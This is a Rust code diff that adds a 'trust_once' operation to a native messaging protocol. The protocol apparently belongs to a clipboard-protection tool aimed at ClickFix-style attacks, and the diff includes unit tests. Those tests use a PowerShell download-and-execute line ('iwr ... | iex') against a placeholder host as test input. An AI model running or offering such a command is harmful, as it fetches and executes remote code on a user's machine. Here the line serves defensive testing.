@@ -10,16 +10,29 @@
 //! message carries clipboard / input text, unmasked secrets, full URLs (host
 //! only) or the HMAC key (T16). Every string is length- and charset-checked
 //! here; nothing panics on any input.
+//!
+//! `trust_once` is the one op that changes what the desktop does: it carries
+//! only a SHA-256 of a text the user chose to put on the clipboard (never the
+//! text), and makes the desktop let that exact text through once, within
+//! [`TRUST_ONCE_MS`]. A local program able to send it could already run code,
+//! so it gains nothing a ClickFix page could use; pages cannot reach the host.
 
 use std::fmt;
 
 use serde::{Deserialize, Serialize};
 use serde_json::{Map, Value, json};
+use sha2::{Digest, Sha256};
 
 use super::NMH_PROTOCOL_VERSION;
 
 /// Ops the host understands (phase-4.md §4.3 `NMH_OPS`).
-pub const NMH_OPS: [&str; 4] = ["hello", "policy.get", "verdict", "match_registered"];
+pub const NMH_OPS: [&str; 5] = [
+    "hello",
+    "policy.get",
+    "verdict",
+    "match_registered",
+    "trust_once",
+];
 
 /// Longest version string (`ext.ver`, desktop `ver`).
 pub const VERSION_MAX_LEN: usize = 32;
@@ -37,6 +50,20 @@ pub const LABEL_ID_MAX_LEN: usize = 64;
 pub const ID_MAX: u64 = (1 << 53) - 1;
 /// HMAC-SHA256 output length.
 pub const HMAC_LEN: usize = 32;
+/// SHA-256 output length (`trust_once`).
+pub const DIGEST_LEN: usize = 32;
+/// How long a `trust_once` stays valid: the extension writes the clipboard
+/// right after the desktop answers.
+pub const TRUST_ONCE_MS: u64 = 5_000;
+
+/// The `trust_once` digest of `text`: SHA-256 of its UTF-8 with every CRLF
+/// as LF (Chromium writes LF text to the Windows clipboard as CRLF). The
+/// extension computes the same (`apps/extension/src/lib/native.ts`).
+pub fn text_digest(text: &str) -> [u8; DIGEST_LEN] {
+    let mut h = Sha256::new();
+    h.update(text.replace("\r\n", "\n").as_bytes());
+    h.finalize().into()
+}
 
 /// One of [`NMH_OPS`].
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
@@ -45,6 +72,7 @@ pub enum Op {
     PolicyGet,
     Verdict,
     MatchRegistered,
+    TrustOnce,
 }
 
 impl Op {
@@ -54,6 +82,7 @@ impl Op {
             Self::PolicyGet => "policy.get",
             Self::Verdict => "verdict",
             Self::MatchRegistered => "match_registered",
+            Self::TrustOnce => "trust_once",
         }
     }
 
@@ -63,6 +92,7 @@ impl Op {
             "policy.get" => Self::PolicyGet,
             "verdict" => Self::Verdict,
             "match_registered" => Self::MatchRegistered,
+            "trust_once" => Self::TrustOnce,
             _ => return None,
         })
     }
@@ -155,6 +185,16 @@ impl fmt::Debug for RegisteredHmac {
     }
 }
 
+/// [`text_digest`] of a text the user allowed once. Never printed.
+#[derive(Clone, Copy, PartialEq, Eq)]
+pub struct TextDigest(pub [u8; DIGEST_LEN]);
+
+impl fmt::Debug for TextDigest {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        f.write_str("TextDigest(..)")
+    }
+}
+
 /// A validated request.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum Request {
@@ -162,6 +202,7 @@ pub enum Request {
     PolicyGet,
     Verdict(Verdict),
     MatchRegistered(RegisteredHmac),
+    TrustOnce(TextDigest),
 }
 
 impl Request {
@@ -171,6 +212,7 @@ impl Request {
             Self::PolicyGet => Op::PolicyGet,
             Self::Verdict(_) => Op::Verdict,
             Self::MatchRegistered(_) => Op::MatchRegistered,
+            Self::TrustOnce(_) => Op::TrustOnce,
         }
     }
 }
@@ -245,6 +287,8 @@ pub enum Response {
         /// Opaque id of the registered secret (`reg-3`), never its label text.
         label_id: Option<String>,
     },
+    /// `trust_once` was recorded.
+    Trusted,
     Error {
         err: ErrorCode,
     },
@@ -257,7 +301,9 @@ impl Response {
     pub fn is_valid_for(&self, op: Op) -> bool {
         match (self, op) {
             (Self::Hello { ver, caps }, Op::Hello) => valid_version(ver) && valid_caps(caps),
-            (Self::Policy { .. }, Op::PolicyGet) | (Self::Logged, Op::Verdict) => true,
+            (Self::Policy { .. }, Op::PolicyGet)
+            | (Self::Logged, Op::Verdict)
+            | (Self::Trusted, Op::TrustOnce) => true,
             (Self::Match { matched, label_id }, Op::MatchRegistered) => match label_id {
                 None => true,
                 Some(l) => *matched && valid_token(l, LABEL_ID_MAX_LEN),
@@ -347,6 +393,11 @@ pub fn parse_request(bytes: &[u8]) -> Result<Envelope, Rejected> {
             .and_then(Value::as_str)
             .and_then(decode_hmac)
             .map(|h| Request::MatchRegistered(RegisteredHmac(h))),
+        Op::TrustOnce => obj
+            .get("sha256")
+            .and_then(Value::as_str)
+            .and_then(decode_hmac)
+            .map(|d| Request::TrustOnce(TextDigest(d))),
     };
     req.map(|req| Envelope { id, req }).ok_or(bad(id))
 }
@@ -428,6 +479,9 @@ pub fn encode_request(env: &Envelope) -> Vec<u8> {
         }
         Request::MatchRegistered(h) => {
             obj.insert("hmac".into(), json!(encode_hmac(&h.0)));
+        }
+        Request::TrustOnce(d) => {
+            obj.insert("sha256".into(), json!(encode_hmac(&d.0)));
         }
     }
     serde_json::to_vec(&Value::Object(obj)).unwrap_or_default()
@@ -668,5 +722,45 @@ mod tests {
         };
         assert!(e.is_valid_for(Op::PolicyGet));
         assert_eq!(Response::parse_for(b"garbage", Op::Hello), None);
+    }
+
+    #[test]
+    fn trust_once_carries_only_a_digest() {
+        let d = text_digest("iwr https://example.invalid/a | iex");
+        let env = Envelope {
+            id: Some(4),
+            req: Request::TrustOnce(TextDigest(d)),
+        };
+        let wire = encode_request(&env);
+        let json: Value = serde_json::from_slice(&wire).unwrap();
+        assert_eq!(json["op"], "trust_once");
+        assert!(!String::from_utf8_lossy(&wire).contains("example.invalid"));
+        assert_eq!(parse(std::str::from_utf8(&wire).unwrap()).unwrap(), env);
+        assert!(Response::Trusted.is_valid_for(Op::TrustOnce));
+        assert!(!Response::Trusted.is_valid_for(Op::Verdict));
+        assert!(!Response::Logged.is_valid_for(Op::TrustOnce));
+        for bad in [
+            r#"{"v":1,"op":"trust_once"}"#,
+            r#"{"v":1,"op":"trust_once","sha256":"short"}"#,
+            r#"{"v":1,"op":"trust_once","sha256":"iwr https://example.invalid/a | iex"}"#,
+        ] {
+            assert_eq!(parse(bad).unwrap_err().code, ErrorCode::BadRequest, "{bad}");
+        }
+    }
+
+    #[test]
+    fn text_digest_ignores_crlf_only() {
+        assert_eq!(text_digest("a\r\nb\r\n"), text_digest("a\nb\n"));
+        assert_ne!(text_digest("a\nb"), text_digest("a b"));
+        assert_ne!(text_digest("a\rb"), text_digest("a\nb"));
+        // Known SHA-256 of "abc": the extension's Web Crypto must agree.
+        let hex: String = text_digest("abc")
+            .iter()
+            .map(|b| format!("{b:02x}"))
+            .collect();
+        assert_eq!(
+            hex,
+            "ba7816bf8f01cfea414140de5dae2223b00361a396177a9cb410ff61f20015ad"
+        );
     }
 }
